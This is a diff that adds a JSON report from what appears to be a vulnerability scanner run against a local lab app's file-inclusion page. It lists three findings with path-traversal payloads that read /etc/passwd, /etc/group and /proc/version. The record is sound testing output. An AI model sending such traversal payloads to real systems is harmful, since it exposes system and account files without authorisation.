@@ -1,0 +1,52 @@
+{
+  "generated_at": "2026-03-02T16:27:07.762591+00:00",
+  "summary": {
+    "findings_count": 3
+  },
+  "findings": [
+    {
+      "type": "param",
+      "url": "http://localhost:3000/vulnerabilities/fi",
+      "method": "GET",
+      "param": null,
+      "payload": "/etc/group",
+      "indicator": "daemon:x",
+      "status_code": 200,
+      "count": 1,
+      "payload_samples": [
+        "/etc/group"
+      ],
+      "response_snippet": ""
+    },
+    {
+      "type": "param",
+      "url": "http://localhost:3000/vulnerabilities/fi",
+      "method": "GET",
+      "param": null,
+      "payload": "/../../../../../../../../../../etc/passwd",
+      "indicator": "root:x:0:0",
+      "status_code": 200,
+      "count": 22,
+      "payload_samples": [
+        "/../../../../../../../../../../etc/passwd",
+        "../../../../../../../../../../../../../../../../../../../../../../etc/passwd",
+        "/etc/passwd"
+      ],
+      "response_snippet": ""
+    },
+    {
+      "type": "param",
+      "url": "http://localhost:3000/vulnerabilities/fi",
+      "method": "GET",
+      "param": null,
+      "payload": "/proc/version",
+      "indicator": "linux version",
+      "status_code": 200,
+      "count": 2,
+      "payload_samples": [
+        "/proc/version"
+      ],
+      "response_snippet": ""
+    }
+  ]
+}
